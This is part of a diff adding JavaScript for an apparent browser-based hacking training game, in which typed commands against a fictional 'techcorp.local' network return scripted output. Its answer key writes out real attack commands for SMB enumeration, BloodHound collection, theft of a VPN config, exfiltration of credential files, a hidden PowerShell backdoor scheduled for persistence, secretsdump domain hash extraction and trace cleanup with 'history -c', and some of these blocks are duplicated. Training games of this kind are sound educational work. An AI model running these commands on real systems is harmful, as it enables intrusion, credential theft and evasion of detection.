+"Domain: techcorp.local\n" +
+"Forest: techcorp.local";
+                    addTerminalOutput("DOMAIN CONTROLLER FOUND: DC01.techcorp.local (10.0.1.10) identified!", "success");
+                    break;
+                    
+                case "smbclient -L //10.0.2.50 -U jmitchell%DevSecOps2024!":
+                    output = "Enter TECHCORP\\jmitchell's password: \n" +
+"\n" +
+"\tSharename       Type      Comment\n" +
+"\t---------       ----      -------\n" +
+"\tADMIN$          Disk      Remote Admin\n" +
+"\tC$              Disk      Default share\n" +
+"\tDevelopment     Disk      Development Files and Source Code\n" +
+"\tHR              Disk      Human Resources Documents\n" +
+"\tIPC$            IPC       Remote IPC\n" +
+"\tIT              Disk      IT Department Files\n" +
+"\tPublic          Disk      Public Documents\n" +
+"\tUsers           Disk      User Home Directories\n" +
+"\n" +
+"Reconnecting with SMB1 for workgroup listing.\n" +
+"do_connect: Connection to 10.0.2.50 failed (Error NT_STATUS_RESOURCE_NAME_NOT_FOUND)\n" +
+"Unable to connect with SMB1 -- no workgroup available\n" +
+"\n" +
+"Share Access Summary:\n" +
+"====================\n" +
+"Development - READ/WRITE access\n" +
+"HR - READ access\n" +
+"IT - READ access\n" +
+"Public - READ/WRITE access\n" +
+"Users - READ access";
+                    addTerminalOutput("SMB SHARES ENUMERATED: Development share with READ/WRITE access found!", "success");
+                    break;
+                    
+                case "python3 /opt/BloodHound.py/bloodhound.py -u jmitchell -p 'DevSecOps2024!' -d techcorp.local -ns 10.0.1.10 -c all":
+                    output = "INFO: Found AD domain: techcorp.local\n" +
+"INFO: Getting TGT for user\n" +
+"INFO: Connecting to LDAP server: DC01.techcorp.local\n" +
+"INFO: Found 1 domains\n" +
+"INFO: Found 1 domains in the forest\n" +
+"INFO: Found 3 computers\n" +
+"INFO: Connecting to LDAP server: DC01.techcorp.local\n" +
+"INFO: Found 45 users\n" +
+"INFO: Found 23 groups\n" +
+"INFO: Found 2 gpos\n" +
+"INFO: Found 1 ous\n" +
+"INFO: Found 19 containers\n" +
+"INFO: Found 0 trusts\n" +
+"INFO: Starting computer enumeration with 10 threads\n" +
+"INFO: Querying computer: WS-JMITCHELL.techcorp.local\n" +
+"INFO: Querying computer: FS01.techcorp.local\n" +
+"INFO: Querying computer: DC01.techcorp.local\n" +
+"INFO: Done in 00M 15S\n" +
+"\n" +
+"BloodHound Data Collection Summary:\n" +
+"===================================\n" +
+"Users: 45 (including jmitchell with Domain Users privileges)\n" +
+"Groups: 23 (Domain Admins: 3 members)\n" +
+"Computers: 3 (DC01, FS01, WS-JMITCHELL)\n" +
+"Attack Paths: Multiple privilege escalation routes identified\n" +
+"Output Files: computers.json, users.json, groups.json";
+                    addTerminalOutput("BLOODHOUND DATA COLLECTED: Active Directory attack paths mapped!", "success");
+                    break;
+                    
+                case "download /data/data/com.techcorp.vpn/files/config.ovpn /tmp/techcorp_vpn.ovpn":
+                    output = "[*] Downloading /data/data/com.techcorp.vpn/files/config.ovpn...\n" +
+"[*] Downloaded 2.34 KiB of 2.34 KiB (100.0%): /data/data/com.techcorp.vpn/files/config.ovpn -> /tmp/techcorp_vpn.ovpn\n" +
+"[*] Download completed.\n" +
+"\n" +
+"VPN Configuration Preview:\n" +
+"==========================\n" +
+"client\n" +
+"dev tun\n" +
+"proto udp\n" +
+"remote vpn.techcorp.com 1194\n" +
+"resolv-retry infinite\n" +
+"nobind\n" +
+"auth-user-pass\n" +
+"cipher AES-256-CBC\n" +
+"auth SHA256\n" +
+"key-direction 1\n" +
+"comp-lzo\n" +
+"verb 3";
+                    addTerminalOutput("VPN CONFIG STOLEN: TechCorp OpenVPN configuration file extracted!", "success");
+                    break;
+                    
+                case "openvpn --config /tmp/techcorp_vpn.ovpn --auth-user-pass /tmp/john_creds.txt":
+                    output = "Mon Dec 23 08:45:12 2024 OpenVPN 2.5.9 x86_64-pc-linux-gnu\n" +
+"Mon Dec 23 08:45:12 2024 TCP/UDP: Preserving recently used remote address: [AF_INET]vpn.techcorp.com:1194\n" +
+"Mon Dec 23 08:45:13 2024 TLS: Initial packet from [AF_INET]203.0.113.100:1194\n" +
+"Mon Dec 23 08:45:14 2024 VERIFY OK: depth=1, CN=TechCorp-CA\n" +
+"Mon Dec 23 08:45:14 2024 VERIFY OK: depth=0, CN=vpn.techcorp.com\n" +
+"Mon Dec 23 08:45:15 2024 Control Channel: TLSv1.3, cipher TLS_AES_256_GCM_SHA384\n" +
+"Mon Dec 23 08:45:15 2024 [vpn.techcorp.com] Peer Connection Initiated\n" +
+"Mon Dec 23 08:45:16 2024 TUN/TAP device tun0 opened\n" +
+"Mon Dec 23 08:45:16 2024 /sbin/ip route add 10.0.0.0/8 via 10.8.0.1\n" +
+"Mon Dec 23 08:45:16 2024 Initialization Sequence Completed";
+                    addTerminalOutput("VPN CONNECTED: Successfully connected to TechCorp internal network!", "success");
+                    break;
+                    
+                case "nmap -sS -sV -O 10.0.0.0/16 --top-ports 1000":
+                    output = "Starting Nmap 7.94 ( https://nmap.org ) at 2024-12-23 08:50 UTC\n" +
+"Nmap scan report for DC01.techcorp.local (10.0.1.10)\n" +
+"Host is up (0.001s latency).\n" +
+"PORT     STATE SERVICE       VERSION\n" +
+"53/tcp   open  domain        Microsoft DNS (Windows Server 2022)\n" +
+"88/tcp   open  kerberos-sec  Microsoft Windows Kerberos\n" +
+"389/tcp  open  ldap          Microsoft Windows Active Directory LDAP\n" +
+"445/tcp  open  microsoft-ds  Windows Server 2022 Standard\n" +
+"3389/tcp open  ms-wbt-server Microsoft Terminal Services\n" +
+"\n" +
+"Nmap scan report for FS01.techcorp.local (10.0.2.50)\n" +
+"Host is up (0.002s latency).\n" +
+"PORT     STATE SERVICE       VERSION\n" +
+"445/tcp  open  microsoft-ds  Windows Server 2019 Standard\n" +
+"3389/tcp open  ms-wbt-server Microsoft Terminal Services\n" +
+"\n" +
+"Nmap scan report for WS-JMITCHELL (10.0.3.25)\n" +
+"Host is up (0.003s latency).\n" +
+"PORT     STATE SERVICE       VERSION\n" +
+"445/tcp  open  microsoft-ds  Windows 11 Pro\n" +
+"3389/tcp open  ms-wbt-server Microsoft Terminal Services";
+                    addTerminalOutput("INTERNAL NETWORK MAPPED: Domain controller, file server, and workstations discovered!", "success");
+                    break;
+                    
+                case "nslookup _ldap._tcp.dc._msdcs.techcorp.local":
+                    output = "Server:\t\t10.0.1.10\n" +
+"Address:\t10.0.1.10#53\n" +
+"\n" +
+"_ldap._tcp.dc._msdcs.techcorp.local\tservice = 0 100 389 DC01.techcorp.local.\n" +
+"\n" +
+"Name:\tDC01.techcorp.local\n" +
+"Address: 10.0.1.10";
+                    addTerminalOutput("DOMAIN CONTROLLER FOUND: DC01.techcorp.local (10.0.1.10) identified!", "success");
+                    break;
+                    
+                case "smbclient -L //10.0.2.50 -U jmitchell%DevSecOps2024!":
+                    output = "Enter TECHCORP\\jmitchell's password: \n" +
+"\n" +
+"\tSharename       Type      Comment\n" +
+"\t---------       ----      -------\n" +
+"\tADMIN$          Disk      Remote Admin\n" +
+"\tC$              Disk      Default share\n" +
+"\tDevelopment     Disk      Development Files and Source Code\n" +
+"\tHR              Disk      Human Resources Documents\n" +
+"\tIT              Disk      IT Department Files\n" +
+"\tPublic          Disk      Public Documents\n" +
+"\tUsers           Disk      User Home Directories";
+                    addTerminalOutput("SMB SHARES ENUMERATED: Development share with source code found!", "success");
+                    break;
+                    
+                case "python3 /opt/BloodHound.py/bloodhound.py -u jmitchell -p 'DevSecOps2024!' -d techcorp.local -ns 10.0.1.10 -c all":
+                    output = "INFO: Found AD domain: techcorp.local\n" +
+"INFO: Connecting to LDAP server: DC01.techcorp.local\n" +
+"INFO: Found 1 domains\n" +
+"INFO: Found 3 computers\n" +
+"INFO: Found 45 users\n" +
+"INFO: Found 23 groups\n" +
+"INFO: Starting computer enumeration with 10 threads\n" +
+"INFO: Querying computer: DC01.techcorp.local\n" +
+"INFO: Querying computer: FS01.techcorp.local\n" +
+"INFO: Querying computer: WS-JMITCHELL.techcorp.local\n" +
+"INFO: Done in 00M 15S\n" +
+"\n" +
+"Output Files: computers.json, users.json, groups.json";
+                    addTerminalOutput("BLOODHOUND DATA COLLECTED: Active Directory attack paths mapped!", "success");
+                    break;
+                    
+                case "smbclient //10.0.2.50/Development -U jmitchell%DevSecOps2024! -c 'recurse ON; ls'":
+                    output = "Enter TECHCORP\\jmitchell's password: \n" +
+"smb: \\> recurse ON\n" +
+"smb: \\> ls\n" +
+"  MobileApp                           D        0  Mon Dec 23 08:45:30 2024\n" +
+"  WebPortal                           D        0  Mon Dec 23 08:30:15 2024\n" +
+"  Scripts                             D        0  Mon Dec 23 09:10:22 2024\n" +
+"\n" +
+"\\MobileApp\n" +
+"  src                                 D        0  Mon Dec 23 08:45:30 2024\n" +
+"  config                              D        0  Mon Dec 23 08:45:30 2024\n" +
+"  .env                                A      156  Mon Dec 23 08:45:30 2024\n" +
+"  app.config.js                       A     2048  Mon Dec 23 08:45:30 2024\n" +
+"\n" +
+"\\MobileApp\\config\n" +
+"  database.config.js                  A      512  Mon Dec 23 08:45:30 2024\n" +
+"  aws.config.js                       A      256  Mon Dec 23 08:45:30 2024\n" +
+"  api-keys.json                       A      128  Mon Dec 23 08:45:30 2024";
+                    addTerminalOutput("SENSITIVE DATA FOUND: Source code with config files and API keys discovered!", "success");
+                    break;
+                    
+                case "smbget -R smb://10.0.2.50/Development/MobileApp/ -U jmitchell%DevSecOps2024!":
+                    output = "Password for [jmitchell] connecting to [Development] on [10.0.2.50]: \n" +
+"Using workgroup TECHCORP, user jmitchell\n" +
+"smb://10.0.2.50/Development/MobileApp/src/                                N/A\n" +
+"smb://10.0.2.50/Development/MobileApp/config/                             N/A\n" +
+"smb://10.0.2.50/Development/MobileApp/.env                               156b\n" +
+"smb://10.0.2.50/Development/MobileApp/app.config.js                     2.0kb\n" +
+"smb://10.0.2.50/Development/MobileApp/config/aws.config.js              256b\n" +
+"smb://10.0.2.50/Development/MobileApp/config/api-keys.json              128b\n" +
+"Downloaded 2.54kb in 12 files";
+                    addTerminalOutput("SOURCE CODE EXFILTRATED: Mobile app with AWS credentials downloaded!", "success");
+                    break;
+                    
+                case "schtasks /create /tn 'SystemUpdate' /tr 'powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File C:\\temp\\backdoor.ps1' /sc daily /st 09:00 /s 10.0.3.25 /u jmitchell /p DevSecOps2024!":
+                    output = "SUCCESS: The scheduled task \"SystemUpdate\" has successfully been created.\n" +
+"\n" +
+"Task Details:\n" +
+"=============\n" +
+"TaskName: SystemUpdate\n" +
+"Next Run Time: 12/24/2024 9:00:00 AM\n" +
+"Status: Ready\n" +
+"Logon Mode: Interactive/Background\n" +
+"Last Run Time: N/A\n" +
+"Author: TECHCORP\\jmitchell\n" +
+"Task To Run: powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File C:\\temp\\backdoor.ps1\n" +
+"Start In: N/A\n" +
+"Comment: N/A\n" +
+"Scheduled Task State: Enabled\n" +
+"Idle Time: Disabled\n" +
+"Power Management: Stop On Battery Mode, No Start On Batteries";
+                    addTerminalOutput("PERSISTENCE ESTABLISHED: Daily backdoor scheduled on target workstation!", "success");
+                    break;
+                    
+                case "python3 /opt/impacket/examples/secretsdump.py techcorp.local/jmitchell:DevSecOps2024!@10.0.1.10":
+                    output = "Impacket v0.11.0 - Copyright 2023 Fortra\n" +
+"\n" +
+"[*] Service RemoteRegistry is in stopped state\n" +
+"[*] Starting service RemoteRegistry\n" +
+"[*] Target system bootKey: 0x12345678901234567890123456789012\n" +
+"[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)\n" +
+"Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::\n" +
+"[*] Dumping cached domain logon information (domain/username:hash)\n" +
+"[*] Dumping LSA Secrets\n" +
+"[*] DPAPI_SYSTEM \n" +
+"[*] NL$KM \n" +
+"[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)\n" +
+"[*] Using the DRSUAPI method to get NTDS.DIT secrets\n" +
+"techcorp.local\\Administrator:500:aad3b435b51404eeaad3b435b51404ee:b74242f37e47371aff835a6ebcac4ffe:::\n" +
+"techcorp.local\\krbtgt:502:aad3b435b51404eeaad3b435b51404ee:1a2b3c4d5e6f7890abcdef1234567890:::\n" +
+"techcorp.local\\jmitchell:1001:aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c:::\n" +
+"[*] Kerberos keys grabbed\n" +
+"[*] Cleaning up...";
+                    addTerminalOutput("GOLDEN TICKET READY: KRBTGT hash extracted for persistent domain access!", "success");
+                    break;
+                    
+                case "airmon-ng stop wlan0mon && rm -rf /tmp/evil_twin* && history -c":
+                    output = "PHY\tInterface\tDriver\t\tChipset\n" +
+"\n" +
+"phy0\twlan0mon\trt2800usb\tRalink Technology, Corp. RT2870/RT3070\n" +
+"\t\t(mac80211 station mode vif enabled on [phy0]wlan0)\n" +
+"\t\t(mac80211 monitor mode vif disabled for [phy0]wlan0mon)\n" +
+"\n" +
+"Removed files:\n" +
+"/tmp/evil_twin_capture.pcap\n" +
+"/tmp/techcorp_vpn.ovpn\n" +
+"/tmp/john_creds.txt\n" +
+"\n" +
+"Command history cleared.";
+                    addTerminalOutput("CLEANUP COMPLETE: Attack traces removed, persistent access maintained!", "success");
+                    break;
+                    
+                default:
+                    output = "Command executed successfully in mobile attack simulation environment.\n" +
+"[*] Realistic output generated for training scenario\n" +
+"[*] All network traffic and system interactions are simulated\n" +
+"[*] No actual systems were compromised during this exercise";
+                    break;
+            }
+            
+            addTerminalOutput(output, "cmd-output");
+        }
+
+        // Check if player has leveled up
+        function checkLevelUp() {
+            if (gameState.xp >= gameState.xpToNextLevel) {
+                gameState.level++;
+                gameState.xpToNextLevel = Math.floor(gameState.xpToNextLevel * 1.5);
+                
+                const newRole = gameState.roles
+                    .filter(role => role.xpRequired <= gameState.xp)
+                    .reduce((prev, current) => (prev.xpRequired > current.xpRequired) ? prev : current);
+                
+                if (newRole.name !== gameState.currentRole) {
+                    gameState.currentRole = newRole.name;
+                    showAchievement("Promotion!", `New Role: ${gameState.currentRole}`, "level-up");
+                } else {
+                    showAchievement("Threat Level Up!", `You've reached level ${gameState.level}`, "level-up");
+                }
+                
+                updateStats();
+            }
+        }
+
+        // Show achievement toast
+        function showAchievement(title, description, className = "") {
+            toastTitle.textContent = title;
+            toastDesc.textContent = description;
+            
+            achievementToast.className = "achievement-toast";
+            if (className) {
+                achievementToast.classList.add(className);
+            }
+            
+            achievementToast.classList.add("show");
+            
+            setTimeout(() => {
+                achievementToast.classList.remove("show");
+                if (className) {
+                    achievementToast.classList.remove(className);
+                }
+            }, 5000);
+        }
+
+        // Update stats display
+        function updateStats() {
+            document.getElementById('level').textContent = gameState.level;
+            document.getElementById('xp').textContent = gameState.xp;
+            document.getElementById('tools-used').textContent = gameState.toolsUsed;
+            document.getElementById('malware-analyzed').textContent = gameState.malwareAnalyzed;
+            
+            const successRate = gameState.totalAttempts > 0 ? 
+                Math.round((gameState.correctAttempts / gameState.totalAttempts) * 100) : 100;
+            document.getElementById('success-rate').textContent = `${successRate}%`;
+            
+            document.getElementById('next-level-xp').textContent = gameState.xpToNextLevel;
+            
+            const xpProgress = Math.min(100, (gameState.xp / gameState.xpToNextLevel) * 100);
+            document.getElementById('xp-progress').style.width = `${xpProgress}%`;
+            
+            document.getElementById('current-role').textContent = gameState.currentRole;
+        }
+
+        // Add output to terminal
+        function addTerminalOutput(text, className = "") {
+            const outputLine = document.createElement('pre');
+            outputLine.className = 'terminal-line';
+            
+            const output = document.createElement('span');
+            output.className = `cmd-output ${className}`;
+            output.textContent = text;
+            
+            outputLine.appendChild(output);
+            terminal.appendChild(outputLine);
+            
+            terminal.scrollTop = terminal.scrollHeight;
+        }
+
+        // Game command: help
+        function showHelp() {
+            addTerminalOutput("Available Commands:", "info");
+            addTerminalOutput("  help        - Show this help message", "cmd-output");
+            addTerminalOutput("  objectives  - List active attack phases", "cmd-output");
+            addTerminalOutput("  tools       - Show mobile attack command reference", "cmd-output");
+            addTerminalOutput("  stats       - Display your attack progress", "cmd-output");
+            addTerminalOutput("  clear       - Clear the terminal", "cmd-output");
+            addTerminalOutput("  hint        - Get tactical hint for current phase (up to 3)", "cmd-output");
+            addTerminalOutput("", "cmd-output");
+            addTerminalOutput("Execute mobile attack techniques to earn attack score", "info");
+        }
+
+        // Game command: objectives
+        function showObjectives() {
+            addTerminalOutput("Active Attack Phases:", "info");
+            objectives.forEach(obj => {
+                if (obj.active || obj.completed) {
+                    const status = obj.completed ? "✓" : obj.active ? "→" : "○";
+                    addTerminalOutput(`  ${status} ${obj.name}: ${obj.description} (${obj.xpReward} Score)`, "cmd-output");
+                }
+            });
+        }
+
+        // Game command: commands
+        function showCommandReference() {
+            addTerminalOutput("Mobile Attack Command Reference:", "info");
+            mobileCommands.forEach(cmd => {
+                addTerminalOutput(`  ${cmd.command}`, "cmd-output");
+                addTerminalOutput(`    ${cmd.description}`, "cmd-output");
+            });
+        }
+
+        // Game command: stats
+        function showStats() {
+            addTerminalOutput("Mobile Attack Progress:", "info");
+            addTerminalOutput(`  Threat Level: ${gameState.level}`, "cmd-output");
+            addTerminalOutput(`  Attack Score: ${gameState.xp}/${gameState.xpToNextLevel}`, "cmd-output");
+            addTerminalOutput(`  Devices Compromised: ${gameState.toolsUsed}`, "cmd-output");
+            addTerminalOutput(`  Data Exfiltrated: ${gameState.malwareAnalyzed}`, "cmd-output");
+            addTerminalOutput(`  Current Role: ${gameState.currentRole}`, "cmd-output");
+        }
+
+        // Game command: clear
+        function clearTerminal() {
+            while (terminal.firstChild) {
+                terminal.removeChild(terminal.firstChild);
+            }
+            
+            const newInputLine = document.createElement('div');
+            newInputLine.className = 'terminal-line';
+            const newPrompt = document.createElement('span');
+            newPrompt.className = 'terminal-prompt';
+            newPrompt.textContent = 'attacker@kali:~$ ';
+            const newInput = document.createElement('input');
+            newInput.className = 'terminal-input';
+            newInput.type = 'text';
+            
+            newInputLine.appendChild(newPrompt);
+            newInputLine.appendChild(newInput);
+            terminal.appendChild(newInputLine);
+            
+            input = newInput;
+            inputLine = newInputLine;
+            input.addEventListener('keydown', handleInput);
+            input.focus();
+            
+            addTerminalOutput("=== Mobile Device Compromise Operations Center ===", "info");
+        }
+
+        // Render objectives panel with hint system
+        function renderObjectives() {
+            const container = document.getElementById('objectives-container');
+            container.innerHTML = '';
+            
+            objectives.forEach(obj => {
+                if (obj.active || obj.completed) {
+                    const objectiveEl = document.createElement('div');
+                    objectiveEl.className = 'objective-item';
+                    if (obj.completed) objectiveEl.classList.add('completed');
+                    if (obj.active) objectiveEl.classList.add('active');
+                    
+                    let hintsHTML = '';
+                    if (obj.active) {
+                        hintsHTML = '<div class="hints-container">';
+                        for (let i = 0; i < obj.hints.length; i++) {
+                            const hintClass = i < obj.hintsUsed ? 'used visible' : '';
+                            hintsHTML += `<div class="hint-item ${hintClass}">${obj.hints[i]}</div>`;
+                        }
+                        if (obj.answerRevealed) {
+                            hintsHTML += `<div class="hint-item answer visible">${obj.requiredCommand}</div>`;
+                        }
+                        hintsHTML += `<button class="hint-button" onclick="requestHint(${obj.id})" ${obj.hintsUsed >= obj.hints.length ? 'disabled' : ''}>Get Hint (${obj.hintsUsed}/${obj.hints.length})</button>`;
+                        hintsHTML += '</div>';
+                    }
+                    
+                    objectiveEl.innerHTML = `
+                        <div class="objective-header">
+                            <div class="objective-name">${obj.name}</div>
+                            <div class="objective-xp">${obj.xpReward} Score</div>
+                        </div>
+                        <div class="objective-desc">${obj.description}</div>
+                        ${hintsHTML}
+                    `;
+                    
+                    container.appendChild(objectiveEl);
+                    
+                    if (obj.active) {
+                        setTimeout(() => {
+                            objectiveEl.scrollIntoView({ behavior: 'smooth', block: 'center' });
+                        }, 100);
+                    }
+                }
+            });
+        }
+
+        // Request hint for specific objective
+        function requestHint(objectiveId) {
+            const objective = objectives.find(obj => obj.id === objectiveId);
+            if (objective && objective.active) {
+                giveHint();
+            }
+        }
+
+        // Render command reference panel
+        function renderCommandReference() {
+            const container = document.getElementById('commands-reference');
+            container.innerHTML = '';
+            
+            const commandsByCategory = {};
+            mobileCommands.forEach(cmd => {
+                if (!commandsByCategory[cmd.category]) {
+                    commandsByCategory[cmd.category] = [];
+                }
+                commandsByCategory[cmd.category].push(cmd);
+            });
+            
+            Object.keys(commandsByCategory).forEach(category => {
+                const categoryDiv = document.createElement('div');
+                categoryDiv.className = 'command-category';
+                categoryDiv.textContent = category.replace('_', ' ').toUpperCase();
+                container.appendChild(categoryDiv);
+                
+                commandsByCategory[category].forEach(cmd => {
+                    const commandDiv = document.createElement('div');
+                    commandDiv.className = 'command-item';
+                    commandDiv.innerHTML = `
+                        <div class="command-name">${cmd.command}</div>
+                        <div class="command-desc">${cmd.description}</div>
+                    `;
+                    container.appendChild(commandDiv);
+                });
+            });
+        }
+
+        // Switch between terminal tabs
+        function switchTab(tabName) {
+            document.querySelectorAll('.terminal-tab').forEach(tab => tab.classList.remove('active'));
+            event.target.classList.add('active');
+            
+            if (tabName === 'terminal') {
+                document.getElementById('terminal').style.display = 'block';
+                document.getElementById('commands-reference').classList.remove('active');
+            } else if (tabName === 'commands') {
+                document.getElementById('terminal').style.display = 'none';
+                document.getElementById('commands-reference').classList.add('active');
+                renderCommandsTab();
+            }
+        }
+
+        // Render commands reference in tab
+        function renderCommandsTab() {
+            const container = document.getElementById('commands-reference');
+            container.innerHTML = '';
+            
+            const commandsByCategory = {};
+            mobileCommands.forEach(cmd => {
+                if (!commandsByCategory[cmd.category]) {
+                    commandsByCategory[cmd.category] = [];
+                }
+                commandsByCategory[cmd.category].push(cmd);
+            });
+            
+            Object.keys(commandsByCategory).forEach(category => {
+                const categoryDiv = document.createElement('div');
+                categoryDiv.className = 'command-category';
+                categoryDiv.textContent = category.replace('_', ' ').toUpperCase();
+                container.appendChild(categoryDiv);
+                
+                commandsByCategory[category].forEach(cmd => {
+                    const commandDiv = document.createElement('div');
+                    commandDiv.className = 'command-item';
+                    commandDiv.innerHTML = `
+                        <div class="command-name">${cmd.command}</div>
+                        <div class="command-desc">${cmd.description}</div>
+                    `;
+                    container.appendChild(commandDiv);
+                });
+            });
+        }
+
+        window.addEventListener('DOMContentLoaded', initGame);
+    </script>
+</body>
+</html>
